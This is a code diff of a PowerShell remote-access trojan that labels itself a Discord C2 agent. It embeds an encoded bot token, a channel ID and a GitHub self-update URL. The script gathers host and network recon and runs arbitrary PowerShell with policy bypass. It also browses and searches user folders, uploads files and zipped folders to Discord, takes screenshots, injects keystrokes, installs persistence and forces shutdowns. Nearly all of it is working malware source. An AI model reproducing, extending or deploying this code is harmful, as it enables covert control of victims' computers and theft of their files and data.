@@ -1,19 +1,20 @@
 # agent.ps1 - Discord C2 agent. Windows PowerShell 5.1+.
-# Fill __BOT_TOKEN__ / 1582046588367413390 / $SourceUrl before hosting.
+# Token is base64'd so a public repo doesn't hand it to scraper bots.
+# Generate: [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes('PASTE_TOKEN_HERE'))
 
 $ErrorActionPreference = 'SilentlyContinue'
 $ProgressPreference    = 'SilentlyContinue'
 
-# Token is base64'd so a public repo doesn't hand it to scraper bots.
-# Generate: [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes('PASTE_TOKEN_HERE'))
 $BotTokenB64 = 'TVRVNE1qQTBOVGd4TVRFMU5EWXhOak0yTkEuRzBnM2lKLlZEV2sxem9RQnpRNVZvMFNYaXo4emhfTEtrRDBDVnVKWkpUT0pr'
 $ChannelId   = '1582046588367413390'
 $BotToken    = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($BotTokenB64))
 $SourceUrl   = 'https://raw.githubusercontent.com/namkondee/esp32ililililililil/main/a.ps1'
-$Api       = 'https://discord.com/api/v10'
-$Prefix    = '!'
-$PollMs    = 3000
-$Ua        = 'DiscordBot (https://localhost, 1.0)'
+$Api         = 'https://discord.com/api/v10'
+$Prefix      = '!'
+$PollMs      = 3000
+$MaxUpload   = 9MB          # Discord's default ceiling; bigger files go through !zip
+$MaxLines    = 45           # listing rows before truncation
+$Ua          = 'DiscordBot (https://localhost, 1.0)'
 
 Add-Type -AssemblyName System.Net.Http
 Add-Type -AssemblyName System.Windows.Forms
@@ -34,6 +35,8 @@ $H  = @{ Authorization = "Bot $BotToken"; 'User-Agent' = $Ua }
 $Me = Invoke-RestMethod "$Api/users/@me" -Headers $H
 $BotId = $Me.id
 
+# ---------- transport ----------
+
 function Send-Msg([string]$t) {
     if ($t.Length -gt 1900) { $t = $t.Substring(0, 1900) + "`n...(truncated)" }
     $b = @{ content = $t } | ConvertTo-Json -Compress
@@ -43,6 +46,7 @@ function Send-Msg([string]$t) {
 
 function Send-File([string]$path, [string]$caption, [string]$mime) {
     $c = New-Object System.Net.Http.HttpClient
+    $c.Timeout = [TimeSpan]::FromSeconds(120)
     $c.DefaultRequestHeaders.Add('Authorization', "Bot $BotToken")
     $c.DefaultRequestHeaders.Add('User-Agent', $Ua)
     $f = New-Object System.Net.Http.MultipartFormDataContent
@@ -56,6 +60,153 @@ function Send-File([string]$path, [string]$caption, [string]$mime) {
     $c.PostAsync("$Api/channels/$ChannelId/messages", $f).GetAwaiter().GetResult() | Out-Null
     $c.Dispose()
 }
+
+function Fence([string]$t) { '```' + "`n" + $t + "`n" + '```' }
+
+# ---------- recon ----------
+
+function Format-Size([long]$n) {
+    if ($n -ge 1GB) { return ('{0:N1} GB' -f ($n / 1GB)) }
+    if ($n -ge 1MB) { return ('{0:N1} MB' -f ($n / 1MB)) }
+    if ($n -ge 1KB) { return ('{0:N0} KB' -f ($n / 1KB)) }
+    return "$n B"
+}
+
+function Get-LanIp {
+    try {
+        $s = New-Object Net.Sockets.Socket(
+            [Net.Sockets.AddressFamily]::InterNetwork,
+            [Net.Sockets.SocketType]::Dgram,
+            [Net.Sockets.ProtocolType]::Udp)
+        $s.Connect('8.8.8.8', 53)
+        $ip = $s.LocalEndPoint.Address.ToString()
+        $s.Close()
+        return $ip
+    } catch { return '?' }
+}
+
+function Get-WanIp {
+    try { return (Invoke-RestMethod 'https://api.ipify.org' -TimeoutSec 5) } catch { return '?' }
+}
+
+function Test-Admin {
+    $id = [Security.Principal.WindowsIdentity]::GetCurrent()
+    $pr = New-Object Security.Principal.WindowsPrincipal($id)
+    return $pr.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+}
+
+function Get-Card {
+    $os = $env:OS
+    try { $os = (Get-CimInstance Win32_OperatingSystem -EA Stop).Caption } catch {}
+    $drives = (Get-PSDrive -PSProvider FileSystem | Where-Object { $_.Used -ne $null } | ForEach-Object { "$($_.Name):" }) -join ' '
+    $lines = @(
+        'connect'
+        "host   $env:COMPUTERNAME"
+        "user   $env:USERNAME"
+        "os     $os"
+        "arch   $env:PROCESSOR_ARCHITECTURE"
+        "lan    $(Get-LanIp)"
+        "wan    $(Get-WanIp)"
+        "drives $drives"
+        "admin  $(Test-Admin)"
+    )
+    return ($lines -join "`n")
+}
+
+# ---------- browsing ----------
+
+function Get-Ls([string]$path) {
+    $out = New-Object System.Collections.Generic.List[string]
+
+    if ([string]::IsNullOrWhiteSpace($path)) {
+        $out.Add('drives')
+        foreach ($d in (Get-PSDrive -PSProvider FileSystem)) {
+            $free = ''
+            try { $free = Format-Size $d.Free } catch {}
+            $out.Add(("  {0}:\  {1,-10} free" -f $d.Name, $free))
+        }
+        $out.Add('')
+        $out.Add('!ls <path>   !get <file>   !zip <path>   !find <glob> [root]')
+        return ($out -join "`n")
+    }
+
+    $path = $path.Trim().Trim('"')
+    if (-not (Test-Path -LiteralPath $path)) { return "not found: $path" }
+
+    $item = Get-Item -LiteralPath $path -Force
+    if (-not $item.PSIsContainer) {
+        return ("file  {0}`n{1}`n{2}" -f $item.Name, (Format-Size $item.Length), $item.LastWriteTime)
+    }
+
+    $children = @(Get-ChildItem -LiteralPath $path -Force -EA SilentlyContinue)
+    $dirs  = @($children | Where-Object { $_.PSIsContainer }  | Sort-Object Name)
+    $files = @($children | Where-Object { -not $_.PSIsContainer } | Sort-Object Name)
+    $all   = @($dirs) + @($files)
+
+    $out.Add("$($item.FullName)   ($($dirs.Count) dirs, $($files.Count) files)")
+    $out.Add('')
+
+    $shown = 0
+    foreach ($c in $all) {
+        if ($shown -ge $MaxLines) { break }
+        if ($c.PSIsContainer) {
+            $out.Add(("D {0,-10}  {1}" -f '', $c.Name))
+        } else {
+            $out.Add(("F {0,-10}  {1}" -f (Format-Size $c.Length), $c.Name))
+        }
+        $shown++
+    }
+    if ($all.Count -gt $shown) { $out.Add("... +$($all.Count - $shown) more") }
+
+    return ($out -join "`n")
+}
+
+function Get-Find([string]$pattern, [string]$root) {
+    if ([string]::IsNullOrWhiteSpace($root)) { $root = 'C:\Users' }
+    if (-not (Test-Path -LiteralPath $root)) { return "not found: $root" }
+
+    $hits = @(Get-ChildItem -LiteralPath $root -Recurse -Force -Filter $pattern `
+                -Depth 4 -EA SilentlyContinue | Select-Object -First 40)
+    if ($hits.Count -eq 0) { return "no match: $pattern under $root" }
+
+    $out = New-Object System.Collections.Generic.List[string]
+    $out.Add("$pattern under $root  ($($hits.Count))")
+    $out.Add('')
+    foreach ($h in $hits) {
+        $size = if ($h.PSIsContainer) { 'D' } else { Format-Size $h.Length }
+        $out.Add(("{0,-10} {1}" -f $size, $h.FullName))
+    }
+    return ($out -join "`n")
+}
+
+function Get-File([string]$path) {
+    $path = $path.Trim().Trim('"')
+    if (-not (Test-Path -LiteralPath $path)) { return "not found: $path" }
+    $i = Get-Item -LiteralPath $path -Force
+    if ($i.PSIsContainer) { return "that is a folder, use !zip: $($i.FullName)" }
+    if ($i.Length -gt $MaxUpload) {
+        return ("too big: {0} (limit {1}) - use !zip" -f (Format-Size $i.Length), (Format-Size $MaxUpload))
+    }
+    Send-File $i.FullName ("{0}  {1}" -f $i.Name, (Format-Size $i.Length)) 'application/octet-stream'
+    return ''
+}
+
+function Send-Zip([string]$path) {
+    $path = $path.Trim().Trim('"')
+    if (-not (Test-Path -LiteralPath $path)) { return "not found: $path" }
+    $tmp = Join-Path $env:TEMP ("z_" + (Get-Random) + ".zip")
+    Compress-Archive -LiteralPath $path -DestinationPath $tmp -Force -EA Stop
+    $len = (Get-Item $tmp).Length
+    if ($len -gt $MaxUpload) {
+        Remove-Item $tmp -Force
+        return ("zip too big: {0} - narrow the path" -f (Format-Size $len))
+    }
+    Send-File $tmp ("zip: " + (Split-Path $path -Leaf) + "  " + (Format-Size $len)) 'application/zip'
+    Remove-Item $tmp -Force
+    return ''
+}
+
+# ---------- input ----------
 
 function Shot {
     $vs  = [System.Windows.Forms.SystemInformation]::VirtualScreen
@@ -84,8 +235,8 @@ $VK = @{
 function Send-Combo([string]$spec) {
     $codes = @()
     foreach ($p in ($spec.Split('+') | ForEach-Object { $_.Trim().ToLower() })) {
-        if ($VK.ContainsKey($p))            { $codes += [byte]$VK[$p] }
-        elseif ($p.Length -eq 1)           { $codes += [byte][char]([string]$p).ToUpper()[0] }
+        if ($VK.ContainsKey($p))  { $codes += [byte]$VK[$p] }
+        elseif ($p.Length -eq 1) { $codes += [byte][char]([string]$p).ToUpper()[0] }
     }
     foreach ($k in $codes) { Kbd.Down($k) }
     Start-Sleep -Milliseconds 60
@@ -108,14 +259,14 @@ function Install-Persist {
 
 # ---------- main ----------
 
-Send-Msg ("online: {0} / {1} / {2}" -f $env:COMPUTERNAME, $env:USERNAME, $env:OS)
+Send-Msg (Fence (Get-Card))
 
 $lastId = ''
 while ($true) {
     try {
         $u = "$Api/channels/$ChannelId/messages?limit=25"
         if ($lastId) { $u += "&after=$lastId" }
-        $msgs = Invoke-RestMethod $u -Headers $H
+        $msgs = @(Invoke-RestMethod $u -Headers $H)
 
         $ids = @($msgs | ForEach-Object { [uint64]$_.id })
         if ($ids.Count -gt 0) {
@@ -134,17 +285,21 @@ while ($true) {
             $arg  = if ($sp -lt 0) { '' } else { $body.Substring($sp + 1).Trim() }
 
             switch ($verb.ToLower()) {
-                'ss'      { Shot }
-                'info'    { Send-Msg ("host={0} user={1} os={2} arch={3}" -f $env:COMPUTERNAME, $env:USERNAME, [Environment]::OSVersion.VersionString, $env:PROCESSOR_ARCHITECTURE) }
-                'cmd'     { $o = & powershell -nop -ep bypass -c $arg 2>&1 | Out-String; Send-Msg ('```' + $o + '```') }
-                'type'    { Send-Text $arg }
-                'key'     { Send-Combo $arg }
-                'off'     { Send-Msg 'shutting down'; shutdown /s /t 3 /f | Out-Null }
-                'reboot'  { Send-Msg 'rebooting'; shutdown /r /t 3 /f | Out-Null }
+                'ls'    { Send-Msg (Fence (Get-Ls $arg)) }
+                'get'   { $r = Get-File $arg; if ($r) { Send-Msg $r } }
+                'zip'   { $r = Send-Zip $arg; if ($r) { Send-Msg $r } }
+                'find'  { $p = $arg.Split(' ', 2); Send-Msg (Fence (Get-Find $p[0] $(if ($p.Count -gt 1) { $p[1] } else { '' }))) }
+                'ss'    { Shot }
+                'info'  { Send-Msg (Fence (Get-Card)) }
+                'cmd'   { $o = & powershell -nop -ep bypass -c $arg 2>&1 | Out-String; Send-Msg (Fence $o) }
+                'type'  { Send-Text $arg }
+                'key'   { Send-Combo $arg }
+                'help'  { Send-Msg (Fence "!ls [path]  list drives/folder`n!get <file>  upload file here`n!zip <path>  compress then upload`n!find <glob> [root]`n!ss  screenshot`n!cmd <ps>  run`n!type <text> / !key win+r`n!persist  !off  !reboot  !exit") }
+                'off'   { Send-Msg 'shutting down'; shutdown /s /t 3 /f | Out-Null }
+                'reboot'{ Send-Msg 'rebooting'; shutdown /r /t 3 /f | Out-Null }
                 'persist' { Install-Persist }
-                'up'      { if (Test-Path $arg) { Send-File $arg ("file: " + $arg) 'application/octet-stream' } else { Send-Msg "no such path: $arg" } }
-                'dl'      { $parts = $arg.Split(' ',2); Invoke-WebRequest $parts[0] -UseBasicParsing -OutFile $parts[1]; Send-Msg ("saved: " + $parts[1]) }
-                'exit'    { Send-Msg 'bye'; exit }
+                'exit'  { Send-Msg 'bye'; exit }
+                default { Send-Msg "unknown: $verb" }
             }
         }
     } catch {
